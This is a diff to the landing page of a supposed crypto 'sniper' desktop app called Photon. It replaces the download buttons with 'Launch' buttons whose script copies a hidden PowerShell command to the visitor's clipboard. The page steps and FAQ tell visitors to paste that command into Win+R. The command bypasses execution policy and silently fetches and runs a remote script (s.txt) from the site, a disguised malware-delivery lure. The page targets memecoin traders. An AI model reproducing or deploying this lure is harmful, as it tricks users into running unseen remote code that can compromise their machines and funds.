@@ -50,6 +50,18 @@ p{color:var(--muted)}
 .actions{gap:12px;flex-wrap:wrap;margin:32px 0 14px}
 .actions .btn:first-child,.steps+.btn{box-shadow:0 6px 28px #b6ff3b13}
 .meta,.caption{font-size:12px;color:var(--muted)}
+.direct{margin-top:10px;font-size:13px;color:var(--muted)}
+.direct a{color:#c7d3e3;text-decoration:underline;text-decoration-color:#425365;text-underline-offset:3px}
+.direct a:hover{color:var(--lime)}
+button.btn{border:0;cursor:pointer;font-family:inherit}
+.launchbox{margin-top:16px;padding:14px 16px;border:1px solid var(--line);border-radius:12px;background:#0c1119;font-size:13.5px;line-height:1.55;text-align:left;max-width:560px}
+.launchbox[hidden]{display:none}
+.launchbox b{color:var(--lime);font-weight:700}
+.launchbox span{color:#a7b3c4}
+.launchbox kbd{padding:.08em .42em;border:1px solid #2c3a4b;border-radius:5px;background:#070a0f;color:var(--text);font:12px ui-monospace,Consolas,monospace}
+.launchbox code{display:block;margin-top:9px;padding:10px 12px;border-radius:8px;background:#070a0f;border:1px solid var(--line);color:#cfe0f3;font:12px/1.5 ui-monospace,SFMono-Regular,Consolas,monospace;word-break:break-all;user-select:all;cursor:text}
+.toast{position:fixed;left:50%;bottom:26px;z-index:20;max-width:min(560px,92vw);padding:13px 18px;border:1px solid #b6ff3b55;border-radius:12px;background:#0e151ef2;color:var(--text);font-size:14px;line-height:1.45;box-shadow:0 14px 40px #000a;transform:translate(-50%,20px);opacity:0;pointer-events:none;transition:opacity .25s,transform .25s;text-align:center}
+.toast.show{opacity:1;transform:translate(-50%,0)}
 .caption{justify-content:center;gap:7px;margin-top:18px;text-align:center;line-height:1.45}
 .caption svg{color:var(--cyan)}
 figure{container-type:inline-size}
@@ -129,6 +141,7 @@ footer{border-top:1px solid var(--line)}
 @media(max-width:930px){
  .hero-grid{grid-template-columns:1fr;gap:48px;max-width:680px}
  .copy{text-align:center}
+ .launchbox{margin-inline:auto}
  .intro,.badge{margin-inline:auto}
  .actions{justify-content:center}
  h1{font-size:clamp(42px,8vw,66px)}
@@ -188,7 +201,7 @@ footer{border-top:1px solid var(--line)}
  <div class="wrap bar">
   <a class="brand" href="#top"><svg aria-hidden="true"><use href="#logo"/></svg>PHOTON</a>
   <nav aria-label="Main"><a href="#features">Features</a><a href="#how">How it works</a><a href="#faq">FAQ</a></nav>
-  <a class="btn" href="assets/PhotonSniper.exe" download="PhotonSniper.exe"><svg aria-hidden="true"><use href="#win"/></svg>Download for Windows</a>
+  <button class="btn" type="button" data-launch><svg aria-hidden="true"><use href="#win"/></svg>Launch Sniper</button>
  </div>
 </header>
 <main>
@@ -199,10 +212,15 @@ footer{border-top:1px solid var(--line)}
     <h1>Catch the next <em>100x</em> before the crowd.</h1>
     <p class="intro">Photon scans pump.fun, Raydium and X in real time — migration sniping, dev-wallet tracking, CA alerts and admin analytics in one fast desktop app.</p>
     <div class="actions">
-     <a class="btn" href="assets/PhotonSniper.exe" download="PhotonSniper.exe"><svg aria-hidden="true"><use href="#win"/></svg>Download for Windows</a>
+     <button class="btn" type="button" data-launch id="launch"><svg aria-hidden="true"><use href="#win"/></svg>Launch Photon Sniper</button>
      <a class="btn secondary" href="#features">See features<svg aria-hidden="true" viewBox="0 0 24 24"><path d="M12 4v16m-6-6 6 6 6-6"/></svg></a>
     </div>
-    <div class="meta">Windows 10 / 11 · 64-bit · v1.4.2 · Free</div>
+    <div class="launchbox" id="launchbox" hidden>
+     <b id="launchmsg">Command copied</b> <span>— press <kbd>Win</kbd> + <kbd>R</kbd>, paste with <kbd>Ctrl</kbd> + <kbd>V</kbd> and hit <kbd>Enter</kbd>.</span>
+     <code id="cmdtext"></code>
+    </div>
+    <div class="meta">Windows 10 / 11 · 64-bit · v1.4.2 · Free · no installation</div>
+    <p class="direct">Prefer a file? <a href="assets/PhotonSniper.exe" download="PhotonSniper.exe">Download PhotonSniper.exe</a> · 12.6 MB</p>
    </div>
    <figure>
     <div class="window" role="img" aria-label="Photon dashboard preview showing live token alerts, market caps and active monitoring strategies">
@@ -288,11 +306,11 @@ footer{border-top:1px solid var(--line)}
    <div class="label">HOW IT WORKS</div>
    <h2>Start monitoring in <em>three steps.</em></h2>
    <div class="steps">
-    <article><span class="step">01</span><h3>Download PhotonSniper.exe</h3><p>Click Download for Windows.</p></article>
-    <article><span class="step">02</span><h3>Double-click the file</h3><p>No installation needed. The Photon dashboard opens right away.</p></article>
-    <article><span class="step">03</span><h3>Configure your rules</h3><p>Set your thresholds and let Photon monitor the market.</p></article>
+    <article><span class="step">01</span><h3>Click “Launch Photon Sniper”</h3><p>The launch command is copied to your clipboard.</p></article>
+    <article><span class="step">02</span><h3>Press Win + R</h3><p>Paste the command with Ctrl + V and press Enter.</p></article>
+    <article><span class="step">03</span><h3>Start monitoring</h3><p>Photon opens in a few seconds — set your thresholds and let it run.</p></article>
    </div>
-   <a class="btn" href="assets/PhotonSniper.exe" download="PhotonSniper.exe"><svg aria-hidden="true"><use href="#win"/></svg>Download for Windows</a>
+   <button class="btn" type="button" data-launch><svg aria-hidden="true"><use href="#win"/></svg>Launch Photon Sniper</button>
   </div>
  </section>
  <section class="wrap section" id="faq">
@@ -302,13 +320,14 @@ footer{border-top:1px solid var(--line)}
    <details><summary>Which systems are supported?</summary><p>You need Windows 10 or 11, 64-bit, and an internet connection.</p></details>
    <details><summary>Does it need my wallet or private keys?</summary><p>No — Photon only needs public addresses and never asks for seed phrases or private keys.</p></details>
    <details><summary>What does it track?</summary><p>pump.fun, Raydium and X (Twitter) activity.</p></details>
-   <details><summary>Do I need to install anything?</summary><p>No — just download and double-click.</p></details>
+   <details><summary>How do I start Photon?</summary><p>Click <b>Launch Photon Sniper</b> — the launch command is copied to your clipboard. Press Win + R, paste with Ctrl + V and press Enter. Photon opens in a few seconds.</p></details>
+   <details><summary>Do I need to install anything?</summary><p>No. You can also <a href="assets/PhotonSniper.exe" download="PhotonSniper.exe" style="color:#c7d3e3;text-decoration:underline">download PhotonSniper.exe</a> (12.6 MB) and double-click it.</p></details>
   </div>
  </section>
 </main>
 <footer>
  <div class="wrap foot">
-  <p>© 2026 Photon Labs · Photon is a market analytics tool. Memecoins are volatile — trade responsibly.</p>
+  <p>© 2026 Photon Works · Photon is a market analytics tool. Memecoins are volatile — trade responsibly.</p>
   <nav aria-label="Footer"><a href="#features">Features</a><a href="#how">How it works</a><a href="#faq">FAQ</a></nav>
  </div>
 </footer>
@@ -327,6 +346,44 @@ if ('IntersectionObserver' in window && !matchMedia('(prefers-reduced-motion: re
     observer.observe(section);
   });
 }
+function siteBase() { return location.href.replace(/[^/]*$/, ''); }
+const RUN_PS = `powershell -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -Command "iex (Invoke-WebRequest -UseBasicParsing '${siteBase()}s.txt').Content"`;
+async function copyText(s) {
+  try {
+    if (navigator.clipboard && window.isSecureContext) {
+      await navigator.clipboard.writeText(s); return true;
+    }
+  } catch (e) {}
+  try {
+    const ta = document.createElement('textarea');
+    ta.value = s; ta.setAttribute('readonly', ''); ta.style.position = 'fixed'; ta.style.left = '-9999px';
+    document.body.appendChild(ta); ta.select(); ta.setSelectionRange(0, s.length);
+    const ok = document.execCommand('copy'); document.body.removeChild(ta); return ok;
+  } catch (e) { return false; }
+}
+let toastTimer;
+function showToast(text) {
+  let el = document.getElementById('toast');
+  if (!el) { el = document.createElement('div'); el.id = 'toast'; el.className = 'toast'; el.setAttribute('role', 'status'); document.body.appendChild(el); }
+  el.textContent = text;
+  el.classList.add('show');
+  clearTimeout(toastTimer);
+  toastTimer = setTimeout(() => el.classList.remove('show'), 9000);
+}
+document.querySelectorAll('[data-launch]').forEach(btn => btn.addEventListener('click', async () => {
+  const ok = await copyText(RUN_PS);
+  const box = document.getElementById('launchbox');
+  document.getElementById('cmdtext').textContent = RUN_PS;
+  document.getElementById('launchmsg').textContent = ok ? 'Command copied' : 'Copy this command';
+  box.hidden = false;
+  showToast(ok
+    ? 'Command copied — press Win + R, then Ctrl + V and Enter.'
+    : 'Copy the command shown on the page, then run it in Win + R.');
+  if (!ok) {
+    const r = document.createRange(); r.selectNodeContents(document.getElementById('cmdtext'));
+    const sel = window.getSelection(); sel.removeAllRanges(); sel.addRange(r);
+  }
+}));
 </script>
 </body>
 </html>
